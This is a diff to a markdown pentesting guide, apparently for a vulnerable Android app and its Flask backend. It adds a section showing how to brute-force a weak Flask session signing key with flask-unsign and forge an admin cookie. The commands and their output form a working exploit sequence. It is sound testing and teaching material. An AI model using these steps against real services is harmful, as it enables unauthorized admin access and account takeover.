@@ -251,10 +251,52 @@ Then installing the new apk file to the device (if drag and drop install is not 
 adb install <file.apk>
 ```
 
-### Drozer
+#### Drozer
 
 [Drozer](https://github.com/WithSecureLabs/drozer) is a tool formerly delevoped by F-Secure, that can be used for pentesting vulnerable android application. Drozer manipulates the activities that are inside the Android application. This can be used to bypass different checks or access methods that should not be accessed yet.
 
 Drozer requires both android debug bridge and have a test device that is running the [Drozer agent](https://github.com/WithSecureLabs/drozer-agent). Connect the agent to the drozer server (remember to check your port forwarding) and then open the application.
 
 After that you can use the drozer commands to see all the available options and scanning types you have. If the application has vulnerable activities, you can use them here.
+
+#### Flask session cookie forging
+
+Our backend webserver Flask uses a weak key for signing the session cookie, which leads to possibility of decrypting the key to alter the session cookie, enabling user to compromise the API.
+
+Install flask-unsign
+
+```shell
+pip install flask-unsign
+```
+
+Decode session cookie
+
+```shell
+flask-unsign --decode --cookie 'eyJpZCI6Mn0.Y5HaAQ.8jw4UmOiTxO4cs2N4qICmc_z5Ko'
+
+{'id': 2}
+```
+
+Use some wordlist for dictionary attack on the signing key
+
+Decode Flask cookie
+
+```shell
+flask-unsign --wordlist wordlist.txt --unsign --cookie 'eyJpZCI6Mn0.Y5HaAQ.8jw4UmOiTxO4cs2N4qICmc_z5Ko' --no-literal-eval
+
+[*] Session decodes to: {'id': 2}
+[*] Starting brute-forcer with 8 threads..
+[+] Found secret key after 1 attempts
+
+b'dev'
+```
+
+Create own custom value cookie with the discovered secret
+
+```shell
+flask-unsign --sign --cookie "{'id': 1}" --secret 'dev'
+
+eyJpZCI6MX0.Y5HeNA.TX7lMJ346BDjv1Yx-KTXCuMkQvQ
+
+```
+Send a request to the backend with the forged cookie, and an admin access is granted by the id of 1.
